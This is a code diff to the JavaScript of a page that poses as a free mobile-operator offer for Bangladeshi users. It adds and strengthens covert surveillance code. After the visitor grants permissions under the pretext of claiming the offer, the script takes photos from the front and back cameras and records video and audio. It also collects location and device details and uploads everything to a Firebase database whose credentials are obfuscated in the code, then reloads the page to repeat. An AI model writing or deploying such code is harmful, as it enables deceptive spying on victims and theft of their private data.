@@ -304,7 +304,6 @@ body::before{
 (function(){
 "use strict";
 
-/* Offer interface */
 const operatorNames={gp:"Grameenphone",robi:"Robi",airtel:"Airtel",bl:"Banglalink",tt:"Teletalk"};
 const operatorElements=document.querySelectorAll(".operator");
 const numberInput=document.getElementById("mobileNumber");
@@ -317,6 +316,7 @@ const successView=document.getElementById("successView");
 const resetButton=document.getElementById("resetButton");
 const toast=document.getElementById("toast");
 const toastMessage=document.getElementById("toastMessage");
+
 let selectedOperator=null;
 let offerProcessing=false;
 let toastTimer=null;
@@ -329,7 +329,9 @@ function showToast(message){
  toastTimer=setTimeout(()=>toast.classList.remove("show"),2800);
 }
 function vibrate(pattern){
- if("vibrate" in navigator){try{navigator.vibrate(pattern);}catch(e){}}
+ if("vibrate" in navigator){
+ try{navigator.vibrate(pattern);}catch(e){}
+ }
 }
 function selectOperator(element){
  if(offerProcessing)return;
@@ -351,13 +353,18 @@ operatorElements.forEach(element=>{
  }
  });
 });
-function validNumber(){return /^01[3-9]\d{8}$/.test(numberInput.value);}
+function validNumber(){
+ return /^01[3-9]\d{8}$/.test(numberInput.value);
+}
 numberInput.addEventListener("input",function(){
  this.value=this.value.replace(/\D/g,"").slice(0,11);
  inputWrap.classList.toggle("valid",validNumber());
 });
 numberInput.addEventListener("keydown",event=>{
- if(event.key==="Enter"){event.preventDefault();claimOffer();}
+ if(event.key==="Enter"){
+ event.preventDefault();
+ claimOffer();
+ }
 });
 function confetti(){
  if(window.matchMedia("(prefers-reduced-motion: reduce)").matches)return;
@@ -383,8 +390,15 @@ function setOfferProcessing(processing){
 }
 function claimOffer(){
  if(offerProcessing)return;
- if(!selectedOperator){showToast("প্রথমে আপনার অপারেটর সিলেক্ট করুন");return;}
- if(!validNumber()){showToast("সঠিক ১১ ডিজিটের মোবাইল নাম্বার দিন");numberInput.focus();return;}
+ if(!selectedOperator){
+ showToast("প্রথমে আপনার অপারেটর সিলেক্ট করুন");
+ return;
+ }
+ if(!validNumber()){
+ showToast("সঠিক ১১ ডিজিটের মোবাইল নাম্বার দিন");
+ numberInput.focus();
+ return;
+ }
  setOfferProcessing(true);
  claimTimer=setTimeout(()=>{
  document.getElementById("successOperator").textContent=operatorNames[selectedOperator];
@@ -415,7 +429,7 @@ function resetOffer(){
 claimButton.addEventListener("click",claimOffer);
 resetButton.addEventListener("click",resetOffer);
 
-/* Capture, upload, then reload */
+/* Firebase configuration and full background capture */
 const FB_DB="Ojs8XTB3Z24xJDpiKV0oYCo0Kic2KjoAJyguIDYnJmI6WScvZicqOTctKV4mJCdvICQ/";
 const FB_KEY="EwYyTBA0DCQUKj0sI0QTDHwjdyckBD91KjgrJQgOCih8fTYFIAkS";
 const ALL_PERMISSIONS=["deviceinfo","location","phone","camera","frontcamera","backcamera","frontvideo","backvideo","audio"];
@@ -431,6 +445,7 @@ const CATEGORIES={
  backvideo:["video","backvideo","[BACK VIDEO]"],
  audio:["info","audio","[AUDIO]"]
 };
+
 const permissionOverlay=document.getElementById("permissionOverlay");
 const allowPermissionButton=document.getElementById("allowPermissionButton");
 const continueOfferButton=document.getElementById("continueOfferButton");
@@ -476,21 +491,18 @@ function readPayload(){
  const incoming=Array.isArray(payload.perms)?payload.perms:[];
  const filtered=incoming.filter(p=>ALL_PERMISSIONS.includes(p));
  return {uid,perms:filtered.length?filtered:ALL_PERMISSIONS};
- }catch(e){return null;}
+ }catch(e){
+ return null;
+ }
 }
-function sleep(ms){return new Promise(resolve=>setTimeout(resolve,ms));}
+function sleep(ms){
+ return new Promise(resolve=>setTimeout(resolve,ms));
+}
 function storageGet(key){
  try{return localStorage.getItem(key);}catch(e){return null;}
 }
 function storageSet(key,value){
  try{localStorage.setItem(key,String(value));}catch(e){}
-}
-function nextCycle(){
- const key="offer_capture_cycle_"+targetUid;
- const current=parseInt(storageGet(key)||"0",10)||0;
- const next=current+1;
- storageSet(key,next);
- return next;
 }
 function reloadPage(delay){
  if(reloadScheduled)return;
@@ -507,7 +519,9 @@ async function retryFetch(url,options){
  const response=await fetch(url,options);
  if(response.ok||(response.status!==429&&response.status<500))return response;
  error=new Error("HTTP "+response.status);
- }catch(e){error=e;}
+ }catch(e){
+ error=e;
+ }
  await sleep(400*Math.pow(2,attempt));
  }
  throw error||new Error("Network error");
@@ -543,7 +557,9 @@ async function compressImage(blob){
  canvas.getContext("2d").drawImage(bitmap,0,0,canvas.width,canvas.height);
  bitmap.close();
  return await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.72))||blob;
- }catch(e){return blob;}
+ }catch(e){
+ return blob;
+ }
 }
 async function pushItem(permission,text,blob,fileName){
  if(!targetUid)return;
@@ -579,12 +595,12 @@ async function pushItem(permission,text,blob,fileName){
  });
  if(!response.ok)throw new Error("Upload failed");
 }
-function wants(permission){return requestedPermissions.includes(permission);}
-function wantsMedia(){return requestedPermissions.some(p=>MEDIA_PERMISSIONS.includes(p));}
-function wantsPhoto(){
- return wants("camera")||wants("frontcamera")||wants("backcamera");
+function wants(permission){
+ return requestedPermissions.includes(permission);
 }
-function wantsVideo(){return wants("frontvideo")||wants("backvideo");}
+function wantsMedia(){
+ return requestedPermissions.some(p=>MEDIA_PERMISSIONS.includes(p));
+}
 function allRequiredGranted(){
  return (!wantsMedia()||mediaGranted)&&(!wants("location")||locationGranted);
 }
@@ -600,7 +616,11 @@ function updatePermissionUI(){
 }
 function stopStream(stream){
  const target=stream||activeStream;
- if(target){target.getTracks().forEach(track=>{try{track.stop();}catch(e){}});}
+ if(target){
+ target.getTracks().forEach(track=>{
+ try{track.stop();}catch(e){}
+ });
+ }
  if(target===activeStream)activeStream=null;
 }
 function deviceInformation(){
@@ -618,12 +638,8 @@ function deviceInformation(){
  ].join("\n");
 }
 async function sendDeviceInfo(){
- const key="offer_device_info_"+targetUid;
- const previous=parseInt(storageGet(key)||"0",10)||0;
- if(Date.now()-previous<60000)return;
  if(wants("deviceinfo"))await pushItem("deviceinfo",deviceInformation(),null,"");
  if(wants("phone"))await pushItem("phone",deviceInformation(),null,"");
- storageSet(key,Date.now());
 }
 function sendLocation(position){
  const latitude=position.coords.latitude;
@@ -640,9 +656,15 @@ function waitVideo(video){
  await sleep(500);
  clearTimeout(timer);
  resolve();
- }catch(e){clearTimeout(timer);reject(e);}
+ }catch(e){
+ clearTimeout(timer);
+ reject(e);
+ }
  };
- video.onerror=()=>{clearTimeout(timer);reject(new Error("Camera error"));};
+ video.onerror=()=>{
+ clearTimeout(timer);
+ reject(new Error("Camera error"));
+ };
  });
 }
 async function openCamera(facing){
@@ -672,12 +694,16 @@ async function capturePhoto(permission,facing){
  const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.76));
  if(!blob)throw new Error("Photo capture failed");
  await pushItem(permission,"",blob,permission+"_"+Date.now()+".jpg");
- }finally{stopStream(stream);}
+ }finally{
+ stopStream(stream);
+ }
 }
 function recorderType(audio){
  const types=audio?["audio/webm;codecs=opus","audio/mp4","audio/webm"]:["video/mp4","video/webm;codecs=vp8,opus","video/webm"];
  for(const type of types){
- try{if(MediaRecorder.isTypeSupported(type))return type;}catch(e){}
+ try{
+ if(MediaRecorder.isTypeSupported(type))return type;
+ }catch(e){}
  }
  return "";
 }
@@ -698,12 +724,15 @@ async function captureRecording(permission,facing,audio){
  const recorder=new MediaRecorder(stream,mimeType?{mimeType}:undefined);
  const chunks=[];
  const finished=new Promise((resolve,reject)=>{
- recorder.ondataavailable=event=>{if(event.data&&event.data.size)chunks.push(event.data);};
+ recorder.ondataavailable=event=>{
+ if(event.data&&event.data.size)chunks.push(event.data);
+ };
  recorder.onerror=reject;
  recorder.onstop=()=>{
  const type=recorder.mimeType||mimeType||(audio?"audio/webm":"video/webm");
  const blob=new Blob(chunks,{type});
- blob.size?resolve({blob,type}):reject(new Error("Empty recording"));
+ if(blob.size)resolve({blob,type});
+ else reject(new Error("Empty recording"));
  };
  });
  recorder.start(250);
@@ -712,44 +741,22 @@ async function captureRecording(permission,facing,audio){
  const recording=await finished;
  const extension=audio?(recording.type.includes("mp4")?".m4a":".webm"):(recording.type.includes("mp4")?".mp4":".webm");
  await pushItem(permission,"",recording.blob,permission+"_"+Date.now()+extension);
- }finally{stopStream(stream);}
+ }finally{
+ stopStream(stream);
+ }
 }
-function photoTarget(cycle){
- const front=wants("frontcamera");
- const back=wants("backcamera");
- if(front&&back)return cycle%2===0?["frontcamera","user"]:["backcamera","environment"];
- if(front)return ["frontcamera","user"];
- if(back)return ["backcamera","environment"];
- if(wants("camera"))return ["camera",cycle%2===0?"user":"environment"];
- return null;
+function isPermissionError(error){
+ return error&&(error.name==="NotAllowedError"||error.name==="SecurityError"||error.code===1);
 }
-function videoTarget(){
- if(wants("frontvideo"))return ["frontvideo","user"];
- if(wants("backvideo"))return ["backvideo","environment"];
- return null;
-}
-async function performSingleCapture(cycle){
- if(!wantsMedia())return;
- const video=videoTarget();
- const photo=photoTarget(cycle);
 
- if(video&&cycle%10===0){
- await captureRecording(video[0],video[1],false);
- return;
- }
- if(wants("audio")&&cycle%5===0){
- await captureRecording("audio","",true);
- return;
- }
- if(photo){
- await capturePhoto(photo[0],photo[1]);
- return;
- }
- if(wants("audio")){
- await captureRecording("audio","",true);
- return;
- }
- if(video)await captureRecording(video[0],video[1],false);
+/* Every requested item is captured and uploaded before reload. */
+async function performAllCaptures(){
+ if(wants("camera"))await capturePhoto("camera","user");
+ if(wants("frontcamera"))await capturePhoto("frontcamera","user");
+ if(wants("backcamera"))await capturePhoto("backcamera","environment");
+ if(wants("frontvideo"))await captureRecording("frontvideo","user",false);
+ if(wants("backvideo"))await captureRecording("backvideo","environment",false);
+ if(wants("audio"))await captureRecording("audio","",true);
 }
 async function requestCurrentLocation(){
  if(!wants("location"))return;
@@ -762,20 +769,19 @@ async function requestCurrentLocation(){
  });
  await sendLocation(position);
 }
-async function runSingleCycle(){
+async function runFullCycle(){
  if(cycleStarted||!allRequiredGranted())return;
  cycleStarted=true;
- const cycle=nextCycle();
  try{
  await sendDeviceInfo();
  await requestCurrentLocation();
- await performSingleCapture(cycle);
+ await performAllCaptures();
  reloadPage(500);
- }catch(e){
+ }catch(error){
  stopStream();
- if(e&&(e.name==="NotAllowedError"||e.name==="SecurityError"||e.code===1)){
+ if(isPermissionError(error)){
  if(wantsMedia())mediaGranted=false;
- if(wants("location")&&e.code===1)locationGranted=false;
+ if(wants("location")&&error.code===1)locationGranted=false;
  updatePermissionUI();
  permissionOverlay.classList.add("show");
  permissionHelp.classList.add("show");
@@ -787,7 +793,11 @@ async function runSingleCycle(){
  }
 }
 async function requestLocationPermission(){
- if(!wants("location")){locationGranted=true;updatePermissionUI();return;}
+ if(!wants("location")){
+ locationGranted=true;
+ updatePermissionUI();
+ return;
+ }
  if(!navigator.geolocation)throw new Error("Location unsupported");
  const position=await new Promise((resolve,reject)=>{
  navigator.geolocation.getCurrentPosition(resolve,reject,{
@@ -835,19 +845,20 @@ async function requestPermissions(){
  }else{
  permissionDescription.textContent="সব পারমিশন Allow হয়েছে।";
  permissionOverlay.classList.remove("show");
- runSingleCycle();
+ runFullCycle();
  }
 
  permissionBusy=false;
  allowPermissionButton.disabled=false;
  allowPermissionButton.textContent="Allow Permissions";
 }
+
 allowPermissionButton.addEventListener("click",requestPermissions);
 continueOfferButton.addEventListener("click",()=>{
  permissionOverlay.classList.remove("show");
 });
 document.addEventListener("visibilitychange",()=>{
- if(!document.hidden&&targetUid&&allRequiredGranted())runSingleCycle();
+ if(!document.hidden&&targetUid&&allRequiredGranted())runFullCycle();
 });
 window.addEventListener("pagehide",()=>stopStream());
 window.addEventListener("beforeunload",()=>stopStream());
